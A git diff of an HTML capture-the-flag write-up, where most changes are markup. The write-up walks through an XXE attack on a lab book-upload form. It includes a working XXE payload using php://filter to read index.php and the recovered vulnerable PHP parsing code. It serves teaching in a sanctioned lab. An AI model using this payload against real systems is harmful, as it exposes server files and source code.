@@ -17,9 +17,9 @@
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
-  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf2">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf2">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf2" defer></script>
   
   <script>
     window.MathJax = {
@@ -81,30 +81,26 @@
 <h2 id="1-initial-reconnaissance">1. Initial Reconnaissance</h2>
 <p>I started by checking the challenge page with <code>curl</code>.</p>
 <p>My first request returned <code>404 Not Found</code> because the hostname had been copied incorrectly. After correcting it to the hostname provided by the challenge, the page responded successfully.</p>
-<div class="language-bash highlight">
-<span></span><code><span class="nb">export</span><span class="w"> </span><span class="nv">TARGET</span><span class="o">=</span><span class="s2">"http://cdcamxwl32pue3e6mgjk31eotrvme5l3n1jwfqz6o-web.cybertalentslabs.com"</span>
+<div class="language-bash highlight"><pre><span></span><code><span class="nb">export</span><span class="w"> </span><span class="nv">TARGET</span><span class="o">=</span><span class="s2">"http://cdcamxwl32pue3e6mgjk31eotrvme5l3n1jwfqz6o-web.cybertalentslabs.com"</span>
 curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span>
-</code></div>
+</code></pre></div>
 <p><strong>Relevant output:</strong></p>
-<div class="language-http highlight">
-<span></span><code><span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span> <span class="m">200</span> <span class="ne">OK</span>
+<div class="language-http highlight"><pre><span></span><code><span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span> <span class="m">200</span> <span class="ne">OK</span>
 <span class="na">Server</span><span class="o">:</span> <span class="l">nginx/1.27.1</span>
 <span class="na">Content-Type</span><span class="o">:</span> <span class="l">text/html; charset=UTF-8</span>
-</code></div>
+</code></pre></div>
 <p>I saved the homepage and searched for forms, input fields, actions, and scripts:</p>
-<div class="language-bash highlight">
-<span></span><code>curl<span class="w"> </span>-s<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>index.html
+<div class="language-bash highlight"><pre><span></span><code>curl<span class="w"> </span>-s<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>index.html
 grep<span class="w"> </span>-nEi<span class="w"> </span><span class="s1">'form|input|action|method|enctype|script|href'</span><span class="w"> </span>index.html
-</code></div>
+</code></pre></div>
 <p>The relevant HTML was:</p>
-<div class="language-html highlight">
-<span></span><code><span class="p">&lt;</span><span class="nt">form</span> <span class="na">action</span><span class="o">=</span><span class="s">""</span> <span class="na">method</span><span class="o">=</span><span class="s">"post"</span> <span class="na">enctype</span><span class="o">=</span><span class="s">"multipart/form-data"</span><span class="p">&gt;</span>
+<div class="language-html highlight"><pre><span></span><code><span class="p">&lt;</span><span class="nt">form</span> <span class="na">action</span><span class="o">=</span><span class="s">""</span> <span class="na">method</span><span class="o">=</span><span class="s">"post"</span> <span class="na">enctype</span><span class="o">=</span><span class="s">"multipart/form-data"</span><span class="p">&gt;</span>
   <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"text"</span> <span class="na">name</span><span class="o">=</span><span class="s">"name"</span> <span class="na">placeholder</span><span class="o">=</span><span class="s">"Your Name"</span> <span class="na">class</span><span class="o">=</span><span class="s">"form-control"</span><span class="p">&gt;</span>
   <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"file"</span> <span class="na">name</span><span class="o">=</span><span class="s">"books"</span> <span class="na">required</span><span class="o">=</span><span class="s">"required"</span><span class="p">&gt;</span>
   <span class="p">&lt;</span><span class="nt">p</span><span class="p">&gt;</span>Only xml files accepted<span class="p">&lt;/</span><span class="nt">p</span><span class="p">&gt;</span>
   <span class="p">&lt;</span><span class="nt">button</span> <span class="na">type</span><span class="o">=</span><span class="s">"submit"</span><span class="p">&gt;</span>Upload<span class="p">&lt;/</span><span class="nt">button</span><span class="p">&gt;</span>
 <span class="p">&lt;/</span><span class="nt">form</span><span class="p">&gt;</span>
-</code></div>
+</code></pre></div>
 <h3 id="analysis">Analysis</h3>
 <p>The form submits a <code>POST</code> request to the same page and uses <code>multipart/form-data</code> for the upload. It contains two fields:</p>
 <table>
@@ -129,8 +125,7 @@ grep<span class="w"> </span>-nEi<span class="w"> </span><span class="s1">'form|i
 <h2 id="2-creating-test-xml-files">2. Creating Test XML Files</h2>
 <p>I created one well-formed XML document and one deliberately incomplete XML document.</p>
 <h3 id="valid-xml">Valid XML</h3>
-<div class="language-bash highlight">
-<span></span><code>cat<span class="w"> </span>&gt;<span class="w"> </span>valid.xml<span class="w"> </span><span class="s">&lt;&lt;'EOF'</span>
+<div class="language-bash highlight"><pre><span></span><code>cat<span class="w"> </span>&gt;<span class="w"> </span>valid.xml<span class="w"> </span><span class="s">&lt;&lt;'EOF'</span>
 <span class="s">&lt;?xml version="1.0"?&gt;</span>
 <span class="s">&lt;books&gt;</span>
 <span class="s">    &lt;book&gt;</span>
@@ -139,67 +134,58 @@ grep<span class="w"> </span>-nEi<span class="w"> </span><span class="s1">'form|i
 <span class="s">    &lt;/book&gt;</span>
 <span class="s">&lt;/books&gt;</span>
 <span class="s">EOF</span>
-</code></div>
+</code></pre></div>
 <h3 id="invalid-xml">Invalid XML</h3>
-<div class="language-bash highlight">
-<span></span><code><span class="nb">printf</span><span class="w"> </span><span class="s1">'&lt;?xml version="1.0"?&gt;&lt;books&gt;&lt;book&gt;'</span><span class="w"> </span>&gt;<span class="w"> </span>invalid.xml
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code><span class="nb">printf</span><span class="w"> </span><span class="s1">'&lt;?xml version="1.0"?&gt;&lt;books&gt;&lt;book&gt;'</span><span class="w"> </span>&gt;<span class="w"> </span>invalid.xml
+</code></pre></div>
 <p>I checked that both files existed:</p>
-<div class="language-bash highlight">
-<span></span><code>ls<span class="w"> </span>-lh<span class="w"> </span>valid.xml<span class="w"> </span>invalid.xml
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>ls<span class="w"> </span>-lh<span class="w"> </span>valid.xml<span class="w"> </span>invalid.xml
+</code></pre></div>
 <p><strong>Output:</strong></p>
-<div class="language-text highlight">
-<span></span><code>-rw-r--r-- 1 zosar zosar  34 Dec 19 22:31 invalid.xml
+<div class="language-text highlight"><pre><span></span><code>-rw-r--r-- 1 zosar zosar  34 Dec 19 22:31 invalid.xml
 -rw-r--r-- 1 zosar zosar 132 Dec 19 22:31 valid.xml
-</code></div>
+</code></pre></div>
 <h2 id="3-testing-the-invalid-xml-upload">3. Testing the Invalid XML Upload</h2>
 <p>I uploaded the incomplete XML document:</p>
-<div class="language-bash highlight">
-<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-i<span class="w"> </span><span class="se">\</span>
+<div class="language-bash highlight"><pre><span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-i<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-F<span class="w"> </span><span class="s2">"name=Zosar"</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-F<span class="w"> </span><span class="s2">"books=@invalid.xml;type=text/xml"</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>tee<span class="w"> </span>invalid_response.txt
-</code></div>
+</code></pre></div>
 <p><strong>Relevant response:</strong></p>
-<div class="language-http highlight">
-<span></span><code><span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span> <span class="m">200</span> <span class="ne">OK</span>
+<div class="language-http highlight"><pre><span></span><code><span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span> <span class="m">200</span> <span class="ne">OK</span>
 <span class="na">Server</span><span class="o">:</span> <span class="l">nginx/1.27.1</span>
 <span class="na">Content-Type</span><span class="o">:</span> <span class="l">text/html; charset=UTF-8</span>
-</code></div>
-<div class="language-html highlight">
-<span></span><code><span class="p">&lt;</span><span class="nt">h3</span><span class="p">&gt;</span>Thanks Zosar for sharing your love<span class="p">&lt;/</span><span class="nt">h3</span><span class="p">&gt;</span>
-</code></div>
+</code></pre></div>
+<div class="language-html highlight"><pre><span></span><code><span class="p">&lt;</span><span class="nt">h3</span><span class="p">&gt;</span>Thanks Zosar for sharing your love<span class="p">&lt;/</span><span class="nt">h3</span><span class="p">&gt;</span>
+</code></pre></div>
 <p>The response did not display an XML parsing error or extracted book content.</p>
 <h3 id="analysis_1">Analysis</h3>
 <p>The <code>200 OK</code> status alone does not prove that malformed XML was parsed successfully. It only shows that the application handled the request and returned its normal page. I used a valid document next to confirm whether XML elements were actually processed.</p>
 <h2 id="4-confirming-xml-parsing-with-a-valid-document">4. Confirming XML Parsing with a Valid Document</h2>
 <p>I uploaded the well-formed XML document and saved the response:</p>
-<div class="language-bash highlight">
-<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span><span class="se">\</span>
+<div class="language-bash highlight"><pre><span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-F<span class="w"> </span><span class="s2">"name=ValidTest"</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-F<span class="w"> </span><span class="s2">"books=@valid.xml;type=text/xml"</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>valid_response.html
 
 grep<span class="w"> </span>-nEi<span class="w"> </span><span class="s1">'thanks|error|warning|book|upload'</span><span class="w"> </span>valid_response.html
-</code></div>
+</code></pre></div>
 <p><strong>Output:</strong></p>
-<div class="language-text highlight">
-<span></span><code>8:    &lt;title&gt;Book Store&lt;/title&gt;
+<div class="language-text highlight"><pre><span></span><code>8:    &lt;title&gt;Book Store&lt;/title&gt;
 31:          &lt;a class="navbar-brand" href="#"&gt;Book Lover&lt;/a&gt;
 42:        &lt;h1&gt;Book Lover&lt;/h1&gt;
 45:        &lt;h3&gt;Thanks ValidTest for sharing your love&lt;/h3&gt;&lt;p&gt;&lt;br /&gt;
 47:        Test Book&lt;br /&gt;
 54:              &lt;input type="file" name="books" required="required"&gt;
 56:              &lt;button type="submit"&gt;Upload&lt;/button&gt;
-</code></div>
+</code></pre></div>
 <h3 id="analysis_2">Analysis</h3>
 <p>The application returned <code>Test Book</code> from the uploaded XML document. This confirms that the server parses the XML and displays text extracted from it. Since user-controlled XML is being parsed, I investigated whether external entities were resolved.</p>
 <h2 id="5-testing-for-xml-external-entity-xxe">5. Testing for XML External Entity (XXE)</h2>
 <p>I tested an external entity that references PHP's <code>php://filter</code> stream. The filter Base64-encodes the target file so that PHP source code is returned as text.</p>
 <p>I created the following XML document:</p>
-<div class="language-bash highlight">
-<span></span><code>cat<span class="w"> </span>&gt;<span class="w"> </span>xxe_index.xml<span class="w"> </span><span class="s">&lt;&lt;'EOF'</span>
+<div class="language-bash highlight"><pre><span></span><code>cat<span class="w"> </span>&gt;<span class="w"> </span>xxe_index.xml<span class="w"> </span><span class="s">&lt;&lt;'EOF'</span>
 <span class="s">&lt;?xml version="1.0"?&gt;</span>
 <span class="s">&lt;!DOCTYPE books [</span>
 <span class="s">  &lt;!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/var/www/html/index.php"&gt;</span>
@@ -210,26 +196,22 @@ grep<span class="w"> </span>-nEi<span class="w"> </span><span class="s1">'thanks
 <span class="s">  &lt;/book&gt;</span>
 <span class="s">&lt;/books&gt;</span>
 <span class="s">EOF</span>
-</code></div>
+</code></pre></div>
 <p>I submitted it through the upload form:</p>
-<div class="language-bash highlight">
-<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span><span class="se">\</span>
+<div class="language-bash highlight"><pre><span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-F<span class="w"> </span><span class="s2">"name=XXETest"</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-F<span class="w"> </span><span class="s2">"books=@xxe_index.xml;type=text/xml"</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>xxe_response.html
-</code></div>
+</code></pre></div>
 <p>Then I searched the response for the greeting and long Base64 values:</p>
-<div class="language-bash highlight">
-<span></span><code>grep<span class="w"> </span>-n<span class="w"> </span>-A3<span class="w"> </span>-B2<span class="w"> </span><span class="s1">'Thanks'</span><span class="w"> </span>xxe_response.html
+<div class="language-bash highlight"><pre><span></span><code>grep<span class="w"> </span>-n<span class="w"> </span>-A3<span class="w"> </span>-B2<span class="w"> </span><span class="s1">'Thanks'</span><span class="w"> </span>xxe_response.html
 grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'[A-Za-z0-9+/]{100,}={0,2}'</span><span class="w"> </span>xxe_response.html<span class="w"> </span><span class="p">|</span><span class="w"> </span>head
-</code></div>
+</code></pre></div>
 <p><strong>Relevant output (shortened):</strong></p>
-<div class="language-html highlight">
-<span></span><code><span class="p">&lt;</span><span class="nt">h3</span><span class="p">&gt;</span>Thanks XXETest for sharing your love<span class="p">&lt;/</span><span class="nt">h3</span><span class="p">&gt;</span>
-</code></div>
-<div class="language-text highlight">
-<span></span><code>PD9waHAKJGZsYWcgPS... [Base64 content shortened]
-</code></div>
+<div class="language-html highlight"><pre><span></span><code><span class="p">&lt;</span><span class="nt">h3</span><span class="p">&gt;</span>Thanks XXETest for sharing your love<span class="p">&lt;/</span><span class="nt">h3</span><span class="p">&gt;</span>
+</code></pre></div>
+<div class="language-text highlight"><pre><span></span><code>PD9waHAKJGZsYWcgPS... [Base64 content shortened]
+</code></pre></div>
 <p>The response contained a long Base64 value beginning with the encoding of a PHP opening tag. This showed that the external entity was resolved and the referenced file content was returned in the response.</p>
 <h3 id="analysis_3">Analysis</h3>
 <p>The test succeeded because the XML parser expanded the external entity. The <code>php://filter</code> wrapper encoded the PHP source as Base64, allowing the source to be returned as text instead of being interpreted as PHP code.</p>
@@ -237,14 +219,12 @@ grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'[A-Za-z
 <p>I saved the server response as <code>xxe_response.html</code>. For repeatable extraction, I created a separate helper script named <code>decode_source.py</code>.</p>
 <p>The script reads the HTML response, locates a Base64 value that decodes to PHP source, decodes it, and redacts the <code>$flag</code> assignment before writing the recovered source to disk.</p>
 <p>Run the helper with:</p>
-<div class="language-bash highlight">
-<span></span><code>python3<span class="w"> </span>decode_source.py<span class="w"> </span>xxe_response.html
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>python3<span class="w"> </span>decode_source.py<span class="w"> </span>xxe_response.html
+</code></pre></div>
 <p>By default, it writes the redacted source to <code>index.php.redacted</code>. I can inspect the relevant section without exposing the flag:</p>
 <p>`[REDACTED]``bash
 sed -n '1,30p' index.php.redacted
-</p><div class="language-text highlight">
-<span></span><code>**Relevant recovered source (flag assignment redacted):**
+</p><div class="language-text highlight"><pre><span></span><code>**Relevant recovered source (flag assignment redacted):**
 
 ```php
 &lt;?php
@@ -277,21 +257,18 @@ if($_FILES){
   $content = nl2br($doc-&gt;textContent);
 }
 ?&gt;
-</code></div><p></p>
+</code></pre></div><p></p>
 <h3 id="analysis-of-the-vulnerable-code">Analysis of the Vulnerable Code</h3>
 <p>Two lines explain the vulnerability:</p>
-<div class="language-php highlight">
-<span></span><code><span class="x">libxml_disable_entity_loader(false);</span>
-</code></div>
+<div class="language-php highlight"><pre><span></span><code><span class="x">libxml_disable_entity_loader(false);</span>
+</code></pre></div>
 <p>This enables external entity loading in the PHP/libxml environment used by the challenge.</p>
-<div class="language-php highlight">
-<span></span><code><span class="x">$doc-&gt;loadXML($xmlstr, LIBXML_NOENT);</span>
-</code></div>
+<div class="language-php highlight"><pre><span></span><code><span class="x">$doc-&gt;loadXML($xmlstr, LIBXML_NOENT);</span>
+</code></pre></div>
 <p>The <code>LIBXML_NOENT</code> option enables entity substitution while loading the XML document. Combined with external entity loading, it allows an uploaded XML document to reference local resources.</p>
 <p>The application then reads the parsed document's text content:</p>
-<div class="language-php highlight">
-<span></span><code><span class="x">$content = nl2br($doc-&gt;textContent);</span>
-</code></div>
+<div class="language-php highlight"><pre><span></span><code><span class="x">$content = nl2br($doc-&gt;textContent);</span>
+</code></pre></div>
 <p>That is why the expanded entity content appeared in the HTTP response.</p>
 <p>The source code also revealed the upload checks:</p>
 <ul>
